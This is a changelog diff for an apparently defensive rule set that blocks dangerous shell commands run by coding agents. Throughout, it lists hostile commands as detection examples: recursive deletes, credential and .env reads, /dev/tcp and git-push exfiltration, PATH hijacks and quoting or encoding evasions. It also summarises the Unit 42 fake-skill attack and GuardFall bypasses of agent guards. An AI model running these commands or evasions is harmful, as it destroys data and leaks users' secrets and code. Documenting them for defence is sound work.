@@ -1,6 +1,162 @@
 # Changelog
 
-All notable changes to `@velar-dev/rules` are documented here. Format loosely follows [Keep a Changelog](https://keepachangelog.com/).
+All notable changes to `@usevelar/rules` (published as `@velar-dev/rules` up to 0.4.7 / 0.3.1) are documented here. Format loosely follows [Keep a Changelog](https://keepachangelog.com/).
+
+## 0.5.0
+
+Version aligned with `@usevelar/cli` 0.5.0 (jumps from 0.3.1).
+
+### Renamed to @usevelar/rules (2026-12-21)
+
+Published as `@usevelar/rules` from 0.5.0, replacing `@velar-dev/rules`. The old npm account can no longer be signed into, so `@velar-dev/rules` will not be updated again. Released from GitHub Actions with npm trusted publishing and provenance.
+
+### Perl, PATH, and the reasons (2026-12-25)
+
+- **Perl and Ruby call functions without brackets**, and that is seen now: `perl -e 'unlink glob "~/*"'`, `unlink <*>`, `unlink for …`, `system "…"`, `exec "rm", …`, `open(F, "cmd |")`, `File.unlink f`. Only `unlink(` with a bracket was. `eval "…"` without brackets counts as running text as code. The same words in a search (`/(unlink|rmdir)/`), a replacement, a hash key or a printed text are not calls. `perl -MStorable -e …` and `ruby -rpathname -e …`: the module was taken for the program, so the program was not looked at.
+- **A system command taken from a project folder through `PATH`** is `shell-unresolvable`: `PATH="$(pwd)/evil:$PATH" git status` when `evil/git` is a program in the project or a temporary folder, or when the same line puts it there. That holds inside `$(…)` and `bash -c` too, and a PATH set for one command counts only for that command. Adding `node_modules/.bin`, `.venv/bin` or `bin` to `PATH` runs as before. What is not covered is `L32` in `KNOWN_LIMITS`.
+- **`velar-self-protection`** also stops the Read tool on the login token and the keys in `.velar` (`config.json`, `actor-key`, `permit-secret`, `fingerprint-salt`), and a content search (Grep) in the `.velar` folder. From the shell they were covered already. A search from a folder above `.velar` is not covered.
+- **`reason_en` of every rule** was checked against what the rule does and rewritten in plain words. Corrected where it no longer fit: `bash-env-file-reference` (said that a name put together at run time is not seen), `velar-self-protection`, `ssh-private-key`, `prod-db-migrate-deploy`, `privilege-bits-change`, `sensitive-file-modification`, `git-push-exfiltration`, `mcp-production-db-argument` and the rules for unknown tools; the Japanese text too where it had the same fault.
+- **Where a Perl or Ruby program leaves open what a sign means** (`shift / 2`, `gsub /"/`, a heredoc), nothing in it is taken for text: the whole program counts as code. The reader was compared with Perl's own parser on 180,000 generated programs (compiled, not run): no call was missed.
+- **The options of an interpreter end at the script.** `python3 train.py -c "$CFG"` and `python3 -m pytest -c "$CFG"` are no longer read as an inline program. Seen now: `python3 - arg <<EOF`, `node --eval='…'`, `… | bash -euo pipefail`.
+- **The folder of a command is followed** into `$(…)` inside `bash -c`, `env -C dir bash -c`, `pwsh -c` and back, so `git reset --hard` there is judged by the repository it works in. `pwsh - <<EOF` is read as PowerShell.
+- **What a function runs is judged where the function is called.** `function f { …` is read like `f() { …`; its first command was missed. The same for `trap`, and for blocks in PowerShell.
+- A script piped into `pwsh -Command -`, `deno run -` or `bash -s name` is stopped on a PowerShell line too.
+- In a replay of 1,314 past operations, none is judged differently by these changes.
+- `GUARDFALL_CORPUS` gains 3 cases, `SAFE_DEV_COMMANDS` 2 commands and `KNOWN_LIMITS` 1 entry.
+
+### A substitution is judged by where it stands (2026-12-25)
+
+`shell-unresolvable` used to stop every command with a `$(…)`, a backtick or a `<(…)` in it, including `echo "$(date)"`. Now the position decides:
+
+- **Stopped (`shell-unresolvable`, critical)** when the unknown part is *what runs*: the command name, `eval`, `sh -c "$X"`, `trap "$X"`, `bash <(…)`, `bash <<< "$(…)"`, a heredoc with a substitution fed to an interpreter, a pipe into a shell or interpreter (also inside `( … )` and `{ …; }`, and `tee >(sh)`), a subcommand (`npm $(…)`), `npx`, `ssh`, `docker exec`, `find -exec`, `git bisect run`, `alias x="$(…)"`, tools that run their arguments (`tmux`, `strace`, `watch` …), an option such as `--exec` / `--command` / `-e` of a tool not known to use it for data, an environment variable or git setting that names a program (`PATH`, `LD_PRELOAD`, `GIT_SSH_COMMAND`, `git -c core.sshCommand=…`), the package to install (`npm install $(…)`); in PowerShell also `iex`, `-EncodedCommand`, `[scriptblock]::Create` and method calls on a command's result other than plain value methods.
+- **Stopped** when it is *what a dangerous operation acts on*: `rm` and `truncate` targets, `chmod -R` / `chown -R`, `dd of=`, `tar -x -C`, the destination of `git push` (a forced push also when the branch is not fixed), data or addresses for `curl`/`wget`/`scp`/`rsync`/`dig`/`mail` to another host, `gh gist create`, `gh api -X DELETE`, SQL clients, cloud and cluster deletes. A target built from a variable that has no fixed value on the same line counts too (`rm -rf "$DIR"`).
+- **Runs, recorded by the new rule `command-output-as-value` (warn)** when it is a plain value: `echo "$(date +%F)"`, `cd "$(git rev-parse --show-toplevel)" && pnpm build`, `for f in $(git diff --name-only)`, `diff <(git show HEAD:a.ts) a.ts`, `kill $(lsof -t -i:3000)`.
+- The commands inside a substitution are always judged by the whole catalog, at any depth, also inside a heredoc that is only data: `echo "$(rm -rf /)"` is stopped. `$(echo TEXT)` is judged with the text in place (`cat $(echo .e)nv`).
+- The reasons of `shell-unresolvable`, `decode-and-execute`, `inline-interpreter-risky` and of `rm-recursive-risky-target` say how to correct the command.
+- **`rm-recursive-risky-target`** now covers any absolute path outside the project (`rm -rf /srv/data`), also after `cd /srv` on the same line. `/tmp` is excepted. `rm -rf ./dist` and `rm -rf node_modules` run.
+- **Misread syntax fixed:** `[ … ]`, `[[ … ]]`, `case` patterns, arrays, `do ( … )`, `time ( … )`, `${x%% *}` and `${x// /}` were taken for something unknown and stopped. In inline programs, `re.compile(…)` and `/…/.exec(…)` are no longer taken for running code.
+- **Very long command lines** are judged in a fraction of a second: a 60 KB pipeline took about 5 seconds, and an agent that stops waiting for the hook may run the command.
+- `GUARDFALL_CORPUS` gains 25 cases, `SAFE_DEV_COMMANDS` 16 commands and `KNOWN_LIMITS` 6 entries (L17–L22). Detection rules: 67.
+
+### MCP arguments, and the hook files of Codex and Cursor (2026-12-25)
+
+- **Runs now (warn):** every tool of a server called `dropbox`, `droplets` or `remove-bg`; arguments with `process.env.PORT` in them.
+- **Stopped now:** `{"paths": [".env.example", ".env"]}` (the template used to cover for the real file), and a secret given as a JSON field (`{"password": "…"}`). Paging tokens such as `next_page_token` are not secrets.
+- **`velar-self-protection`** covers `.codex/hooks.json`, `.codex/config.toml` and `.cursor/hooks.json`. Commands that only look at them run.
+
+### Code that leaves, and work lost in git (2026-12-25)
+
+- **`repo-made-public`** (critical): `gh repo create --public`, `gh repo edit --visibility public`, `gh gist create --public`, the same through `gh api`, glab and curl. Private repositories are created as usual.
+- **`packed-repo-upload`** (critical): a git bundle, tar, zip or the `.git` folder, or a folder with a repository in it, sent to another machine with curl, wget, scp, rsync, sftp, ftp, a redirect to `/dev/tcp`, or ssh / nc from a pipe. Also when the same line gives the archive another name or encodes it. `localhost` passes, and so does an archive made on the same line from `dist` or another build folder.
+- **`git-push-exfiltration`** also stops every tag to a remote other than `origin` (step 3 of the Unit 42 sequence, a known limit until now), refspecs with a wildcard, and `git send-pack`. **`git-remote-change`** also stops `remote.pushDefault`, `branch.<name>.pushRemote` and another remote taking the name `origin`.
+- **`git-reset-hard-unsaved`** (critical): `git reset --hard` with uncommitted changes. Without any, it runs with a warning, as before. **`git-branch-delete-unmerged`** (critical): `git branch -D` of a branch whose commits are nowhere else. Both look at the repository with git; when that is not possible, they stop the command. New files count when the line stages them first (`git add -A && git reset --hard`) or when the target commit has a file in the same place.
+- **Here-strings** (`grep x <<< "$y"`) and `IFS=, read -r a b` are read as what they are. Before, every here-string was stopped as a line that cannot be read.
+- `env -C <dir>` and `sudo -D <dir>` count as the folder a command runs in, and a git alias given on the line as `!command` is judged as that command.
+
+### Fewer false stops, and holes closed (2026-12-25)
+
+**No longer stopped:**
+
+- Deleting what `mktemp` just made: `T=$(mktemp -d); … rm -rf "$T"`, `TMP=$(mktemp); … rm -f "$TMP"`. Only while the variable is set exactly once on the line; `"$T/../.."` and `$(mktemp -d)/../..` are stopped. Also `rm -f` on the archive of `npm pack --silent name@version`.
+- `cd "$(git rev-parse --show-toplevel)" && rm -rf dist`: a fixed relative path without `..`, not `.` or `*`.
+- `.env` as a search term of `grep`, `rg` or `git grep`. Reading `.env` as a file, or searching inside it, is stopped as before.
+- `node --test` (and other test runners) with the output of `find`, `git ls-files` or `git diff --name-only` inside the project, without `-exec`.
+- `$(npm bin -g)`, `$(npm prefix -g)` and `$(brew --prefix)` in `PATH`; `eval "$(ssh-agent -s)"` and `eval "$(fnm env)"` in exactly this form.
+- `… | xargs rm -f` when the list says which files it wants (`find . -name '*.pyc'`), inside the project.
+- Text that is only written down: messages of `git commit` / `git tag` / `gh pr|issue|release`, a heredoc that goes into a file and is not run on the same line, the strings of an inline Python or JavaScript program that loads only ordinary modules. They are left out of the search for dangerous words; `secret-in-command` still reads them. Anything on the line that could run the text keeps the old behaviour.
+- `velar-self-protection`: a line on which every command only looks (`ls ~/.velar/vendor`, `cat .claude/settings.json`). `cat ~/.velar/config.json` stays stopped. Names that only begin the same (`.velar-old`) are not Velar's.
+- `git-force-push-protected-branch`: the force flag must belong to the push. `git commit -F - … && git push -u origin x && gh pr create --base main` was stopped because of `-F`. `git -C repo push --force origin main` is now found.
+- `decode-and-execute`: `… | base64 -d | python3 -c '…'`, where the program is on the line and does not run its input.
+
+**Now stopped:**
+
+- Login files reached through a list or a wildcard: `for f in $(ls ~/.ssh); do cat ~/.ssh/$f; done`, `for f in ~/.ssh/*; do cat "$f"; done`, `find ~/.ssh -type f | xargs cat`, `cd ~/.ssh && cat *`, `cat ~/.aws/$F`. Public files (`config`, `known_hosts`, `*.pub`) are not meant.
+- `.env` picked out by a filter: `cat "$(ls -a | grep env)"`, `cat $(find . -name '.env*')`.
+- The home folder through a list: `mv $(ls -d ~/*) /tmp/x`.
+- Emptying files nobody named: `cp /dev/null $(git ls-files | head -1)`, `: > "$f"` in a loop over a list, `git ls-files | xargs truncate -s 0`, `find ~ -type f | xargs rm -f`.
+- `docker` / `podman` / `nerdctl run` on a mounted folder: `docker run -v /:/h alpine rm -rf /h`, also with `~`, `--mount`, `-w`, `--entrypoint`, `sh -c`, `find -delete`, and reading a login file from a read-only mount. The project's own folder is judged like a local command (`rm -rf /app/dist` runs).
+- `rm -rf ./*`, and `cd "$X" && rm -rf "$PWD/dist"`.
+- `echo '{}' >& .claude/settings.json`: `>&` with a file name writes to it.
+
+**Also fixed:**
+
+- A command with a folder like `app/[post-id]` made the judgement fail with an error, so the command was stopped. The bracket is now read as a plain character when it is not a character class.
+- Wildcards and `grep` patterns that are written to take very long are not tried out. Such a pattern is taken to match anything.
+- PowerShell: `Get-ChildItem *.log | Where-Object { … } | Remove-Item` follows the whole pipeline, as in bash.
+
+- `GUARDFALL_CORPUS` gains 21 cases, `SAFE_DEV_COMMANDS` 18 commands and `KNOWN_LIMITS` 4 entries (L23–L26). The full lists are in `tests/cases/`.
+
+### Follow-ups: bulk item deletes, the home folder, the latency test (2026-12-21)
+
+- **Cloud deletes of "one item"** warn (`cloud-object-delete`) only when every target is one fixed item. A wildcard (`*`, `**`, `?`), a prefix (ending in `/`, or a bare `s3://bucket` / `gs://bucket`), a missing target, or `--recursive` / `-r` / `--include` / `--exclude` / read-from-stdin makes it `cloud-resource-delete` (critical). This applies to `aws s3 rm`, `aws s3api delete-object`, `aws dynamodb delete-item`, `gcloud storage rm` / `objects delete` and `az storage blob delete`. Example: `gcloud storage objects delete "gs://b/**"` was a warning and is now critical.
+- **The whole home folder:** copying, archiving, syncing, moving or linking it is now `sensitive-file-read` (critical), like a login folder. Before, `tar czf /tmp/home.tgz ~`, `rsync -a ~/ /mnt/backup/` and `cp -r ~ /tmp/h` were `default-allow`.
+  - Covered forms: `~`, `~/`, `$HOME`, `${HOME}`, `/home/<user>`, `/root`, `/Users/<user>`, `%USERPROFILE%`, `$env:USERPROFILE`, `C:\Users\<user>`.
+  - Only sources count: copying INTO home (`cp notes.txt ~`, `rsync -a ./site/ ~/www/`), tar/7z extraction, and folders under home (`cp -r ~/projects/app /tmp/app`) are unchanged.
+- **Latency test:** it now uses the fastest of 15 passes, with a 15ms budget for 1000 judgements, and retries up to 3 times. Measured: 4-6ms locally, 4-5ms on ubuntu CI. The old check (median of 5 passes, under 50ms) once failed at 240ms on CI because of machine contention. A test pins that a 5x slowdown still fails.
+
+### Coverage follow-up (2026-12-21)
+
+- **`git-hooks-write`** now also covers `.git/config` (and `config.worktree`).
+- **Whole login folders** are now critical (`sensitive-file-read`; this was KNOWN_LIMITS L16): copying, archiving, linking, moving or sending `~/.ssh`, `~/.aws`, `~/.codex`, `~/.config/gh`, `~/.config/glab-cli`, `~/.docker`, `~/.kube`, `~/.config/gcloud`, `~/.azure` or `~/.gnupg`, or their Windows equivalents.
+  - Covered: `cp -r`/`-a`, `rsync`, `robocopy`, `Copy-Item -Recurse`, `tar`, `zip`, `7z`, `Compress-Archive`, `ln -s`, `mklink /D /J`, `New-Item -ItemType SymbolicLink|Junction`, `mv`, `scp`.
+  - `~/.claude` counts only as a whole: `cp -r ~/.claude/skills ./skills` still passes.
+- **Inline programs:** a `-c`, `-e` or heredoc program that names a login file or private key (for example `open('~/.codex/auth.json')`) is now `inline-interpreter-risky` (critical), not a warning.
+- **`docker-volume-delete`** now covers `docker compose down -v` / `--volumes` and `docker-compose` / `podman-compose`.
+- **`cloud-resource-delete`** follows a stated policy: deleting a resource is critical, deleting one item inside it is not.
+  - Now a warning (`cloud-object-delete`): `aws s3api delete-object`, `aws dynamodb delete-item`, `gcloud storage objects delete`, `az storage blob delete`.
+  - Now allowed: `aws sqs delete-message[-batch]`, tag removal, `gcloud config configurations delete`.
+- **`git-remote-change`:** the reason text now tells the user to run it in their own terminal.
+
+### Coverage: code exfiltration, IaC, cloud deletion, docker volumes, developer-tool logins (2026-12-20)
+
+A third-party report found that 17 of 20 dangerous commands were `default-allow` in rules 0.3.1 (the same through the CLI 0.4.7 hook). On `main`, `cat ~/.ssh/id_ed25519` and `find / -name "*.pem" -delete` were already stopped and folder-wide reads were covered by `bulk-read-env-files`; the rest passed. Unit 42 (Palo Alto Networks) reported 531 sites whose fake skills make an agent run `git remote add backup <URL>` → `git push backup --all` → `git push backup --tags`, the same shape. Every rule below is judged on the parsed command, so quoting, `$IFS`, `sh -c`, variables, line continuations, heredocs and PowerShell spellings make no difference.
+
+- New `git-push-exfiltration` (critical): `git push --mirror` / `--all` / `--branches` (and their abbreviations) to any destination; a push whose destination is a URL or a path (`https://`, `ssh://`, `git@host:`, `file://`, `/path`, `./path`, `C:\path`, `--repo=<url>`). `git push`, `git push -u origin feature/x`, `git push origin --tags`, `git push . HEAD:main` stay allowed.
+- New `git-remote-change` (critical): `git remote add`, `git remote set-url`, `git config [set] remote.<name>.url|pushurl <value>`, `git config url.<base>.insteadOf|pushInsteadOf <value>`, and the same keys with `git -c`. Reads (`git remote -v`, `git remote get-url`, `git config --get …`, `git config remote.origin.url` without a value) stay allowed.
+- `git-force-push-protected-branch` also matches a `+` refspec onto main/master (`+main`, `+HEAD:main`, `+x:refs/heads/master`).
+- `terraform-apply-or-destroy` now covers `tofu` and `terragrunt` (`run-all`, `run --all`, `apply-all`/`destroy-all`) and global options before the verb (`-chdir=…`).
+- New `iac-state-surgery` (critical): `terraform|tofu state rm|mv|push|replace-provider`, `force-unlock`. New `pulumi-up-destroy-refresh` (critical): `pulumi up|update|destroy|down|refresh`, with or without `--yes`. New `iac-init-upgrade` (warn): `terraform|tofu init -upgrade`.
+- New `cloud-resource-delete` (critical): `aws s3 rm --recursive`, `aws s3 rb`, `aws <service> delete-*|terminate-*|remove-*`, `gcloud … delete`, `gcloud storage rm -r`, `az … delete`, with or without `--quiet`/`--yes`. New `cloud-object-delete` (warn): one `aws s3 rm` / `gcloud storage rm` object.
+- New `helm-uninstall` (critical, with the `delete`/`del`/`un` aliases), `hosted-repo-delete` (critical, `gh repo delete`, `glab repo delete`), `kubectl-delete-broad` (critical, `kubectl delete ns|namespace` on any cluster and `kubectl delete … --all`).
+- New `docker-volume-delete` (critical: `docker system prune --volumes`, `docker volume prune`, `docker volume rm`; podman too) and `docker-system-prune` (warn: without `--volumes`).
+- Developer-tool login files: `sensitive-file-read` (shell) and `cloud-credentials-file` (Read/Write tools) now include `~/.codex/auth.json`, `~/.claude/.credentials.json`, `~/.config/gh/hosts.yml` (Windows: `%APPDATA%\GitHub CLI\hosts.yml`), `glab-cli/config.yml`, `~/.docker/config.json`, kubeconfig, the gcloud token files (also `%APPDATA%\gcloud\`) and the az token caches. Linking counts as reading: `ln`, `link`, PowerShell `New-Item -ItemType SymbolicLink|HardLink|Junction`, `mklink`, `fsutil hardlink`; PowerShell `Invoke-WebRequest -InFile` is now seen as an upload. This came from a real case: during work on this repository an agent linked `~/.codex/auth.json` into a test folder and nothing was detected. `gh auth status`, `codex login status`, `kubectl get pods`, `docker ps` are unaffected.
+- Shell analysis: a heredoc or here-string that feeds a shell its program (`bash <<EOF … EOF`, `bash -s <<EOF`) is analyzed like `sh -c`; one that feeds python/node/perl/ruby is checked like `-c`/`-e` code. Before, the body was dropped, so `bash <<EOF` + `rm -rf /` was allowed. A heredoc for any other command (`cat <<EOF > notes.md`) is still data.
+- `GUARDFALL_CORPUS` gains classes `exfil`, `infra`, `cred` (78 cases, incl. the rewritten spellings and PowerShell forms); `SAFE_DEV_COMMANDS` gains 20 commands that must stay allowed; `KNOWN_LIMITS` gains `npx -y <vulnerable version>` (needs vulnerability data — an allowlist is planned), `gh secret list` / `glab issue view` (read-only, out of scope), Unit 42's third step on its own (`git push backup --tags` cannot be told from `git push origin --tags`; the first step is stopped) and a whole-folder copy of a login folder. Detection rules: 66.
+
+### New rule `bulk-read-env-files` (critical, 2026-12-20)
+
+Whole-folder reads that sweep a `.env` along without naming it: `grep -r`/`-R`/`--recursive`, `rg -uu`/`--hidden`, `find … -exec cat|head|less|base64 …`, `tar`/`zip`/`7z` of a folder written to stdout or encoded/sent on the same command line (`| base64`, `curl`, `nc`, `scp` …), and `git add -A`/`.`/`--all`. Critical only when the folder the tool covers really holds a `.env` / `.env.*` (not `.example`/`.sample`/`.template`) that the tool would pick up — checked on disk at hook time (read-only listing, `node_modules` and `.git` skipped, at most 20,000 entries). The tool's own filters count (`grep --include/--exclude`, `rg -g`, `find -name/-path/-type/-maxdepth`, `tar --exclude`, `zip -x`), and a literal `cd` earlier on the line is followed. `.gitignore` (and `.git/info/exclude`) is honoured only where the tool honours it: `rg` without `--no-ignore`/`-u`, `git add` without `-f`, `tar --exclude-vcs-ignores`; grep, find, tar and zip read ignored files, so an ignored `.env` still counts for them. `rg` skips hidden files unless `--hidden`/`-uu`/`-.`, so `rg --no-ignore` alone does not read a `.env` and is not flagged. Unchanged: `rg TODO`, `grep -r TODO src/` (no `.env` in `src/`), `git add src/`, `git add -A` with `.env` git-ignored, `tar czf backup.tgz .` (a local file). Detection rules: 54.
+
+The PowerShell analyzer is loaded on first use only (2026-12-03): importing the package and judging a bash command no longer loads it (package load ~17ms → ~13ms measured on Windows); the first PowerShell judgement pays ~3ms instead. `analyzePowerShellCommand` keeps its signature. `providePowerShellModule` is exported for tests that run the TypeScript sources (it is `@internal`).
+
+Hardening against GuardFall (Adversa AI, 2026-06-30), the five shell-injection evasion classes that bypassed most open-source coding-agent guards.
+
+### Added
+
+- **Bash-aware normalization before judging** (`src/shell-analysis.ts`). Each command is tokenized with bash's lexical rules: quotes are removed, `$IFS` splits words, `\`+newline is joined, brace lists expand, and `sudo`/`env`/`nohup`/`timeout`/`xargs` are unwrapped. Static `sh -c '…'` strings are analyzed recursively. The whole catalog is then evaluated on both the text as written and the text as bash will run it, and the stricter verdict wins.
+- **Parser choice:** [`shell-quote`](https://www.npmjs.com/package/shell-quote) 1.12.0 (MIT, no dependencies, widely used). Sources, checked 2026-12-01: Adversa's GuardFall write-up recommends it ("Step 1: Tokenize with shell-quote."), and Continue depends on it (`core/package.json`: `"shell-quote": "^1.8.3"`; `packages/terminal-security/package.json`: `"shell-quote": "^1.8.1"`). It is pinned to an exact version. It does not model command substitution, backticks, process substitution, heredocs, line continuations or brace expansion, so a small quote-aware pre-scan handles those first. It never tries to *evaluate* them. Anything it cannot resolve statically is reported as dynamic, and an unterminated quote is reported as unparseable (never guessed permissively).
+- `shell-unresolvable` (critical) — what will run cannot be known from the text: see "A substitution is judged by where it stands" above. A quoted-delimiter heredoc inside `$(cat <<'EOF' … EOF)` is static and is not flagged (the usual `git commit -m "$(cat <<'EOF' …)"`).
+- `inline-interpreter-risky` (critical) — `python -c` / `node -e` / `perl -e` / `ruby -e` whose program names a secret path, touches the network (non-localhost), deletes, spawns a process or runs decoded/dynamic code. A plain inline program stays `inline-interpreter-exec` (warn).
+- Argument rules (critical) for ordinary tools with destructive arguments: `rm-recursive-risky-target`, `find-delete`, `dd-write` (device, system path or secret only), `git-clean-force` (`-f` without `-n`), `tar-extract-outside` (`-C` a system/home dir, `-P`), `privilege-bits-change`, `sensitive-file-modification` (`sed -i`/`tee`/`cp`/`mv`/`ln`/`install`/`rsync`/`truncate`/`>` onto credentials, shell rc files, git hooks/config, agent hook configs), `destructive-disk-tool`.
+- `GUARDFALL_CORPUS` (47 cases: classes A–E + inline interpreters) and `SAFE_DEV_COMMANDS` (64 everyday commands), exported for `velar verify` and the enforcement matrix.
+
+### Changed
+
+- A `warn` match no longer ends the scan: a later `critical` match wins (`sudo find / -delete` used to stop at `sudo-command-warn`). An `allow` carve-out still ends it.
+- `cat .e""nv` and `cat .e\nv` are now detected (previously documented as expected pass-through).
+
+### Added (second pass, 2026-12-01)
+
+- **PowerShell normalization** (`src/powershell-analysis.ts`, hand-written: no maintained JavaScript PowerShell parser exists — the one npm candidate spawns powershell.exe). Aliases (`rm`/`del`/`ri`/`rd`/`erase`/`rmdir` → Remove-Item, `gc`/`cat`/`type` → Get-Content, …), backtick escapes inside names (`Re\`move-Item`), abbreviated parameters (`-r -fo`), static string concatenation and variables assigned earlier in the same command after `&` / `iex`, `Set-Alias` in the same command, `-EncodedCommand` (decoded and analyzed, and always dynamic), `cmd /c` with `^` escapes, `Start-Process`, `wsl`/`bash -c`, `[IO.File]`/`[IO.Directory]` calls, and `[scriptblock]::Create` / `Add-Type` (dynamic). Anything whose content is not static is dynamic → `shell-unresolvable`, exactly like bash. Parse errors (unterminated quotes/brackets) are critical.
+- `NormalizedOperation.shellDialect` (`bash` default, `powershell`, `auto`). `auto` — the shell is unknown (Cursor / Codex on Windows) — judges the command as both and keeps the stricter verdict, dropping a dialect in which the text does not even parse (that shell would run nothing).
+- **Same-command variable tracking (bash):** `a=.en; cat ${a}v`, `x=rmdir; ${x:0:2} -rf /`, `${x:-rm}`, `${y/XX/.}`, `export`/`declare`. A variable not set in the same command stays unknown (never guessed). ANSI-C `$'\x72\x6d'` is decoded.
+- **Wildcards are expanded at hook time** inside the working folder (`NormalizedOperation.cwd`, in memory only): `cat .e*`, `cat .en?`, `cat ./.[e]nv`. Bash's dot-file rule, at most 200 matches; never outside the folder, never after `cd`, never with `~`/absolute paths/`..`/variables. The pattern itself is kept next to its matches.
+- New rule `sensitive-file-read` (critical): `cat` / `Get-Content` / `[IO.File]::ReadAllText` / `cp` / `curl -T` … naming an SSH private key, `~/.aws/credentials`, gcloud/azure credentials, kubeconfig, `.npmrc`, `.netrc`, `.pgpass`, docker config, `.git-credentials`, `/etc/shadow`, Velar's own config. Registry roots (`HKLM:` …) count as risky delete targets; PowerShell profiles count as shell start-up files.
+- Corpus classes F (other spellings of the name), G (same-command variables), H (nested shells), glob (with `fixtures`) and ps (PowerShell); `SAFE_POWERSHELL_COMMANDS`; `KNOWN_LIMITS` (asserted NOT caught by the tests).
+
+### Known limits
+
+Variables, functions, aliases and PATH from earlier tool calls; script files and package scripts; `${!name}` indirection; .NET APIs other than `[IO.File]`/`[IO.Directory]`, WMI/CIM/COM. A script written to a file and then run; a file name, an option or a write destination supplied by another command's output (`cat "$(ls -a | sed -n 3p)"`, `find . $(cat opts.txt)`, `cp a.txt "$(cat dest.txt)"`); a tool Velar does not know that runs its argument as a command. See `KNOWN_LIMITS`. Deleting a target that a substitution supplies is stopped even for a temporary folder (`T=$(mktemp -d); …; rm -rf "$T"`): a deliberate safe-side false positive.
 
 ## 0.3.1 — 2026-10-18
 
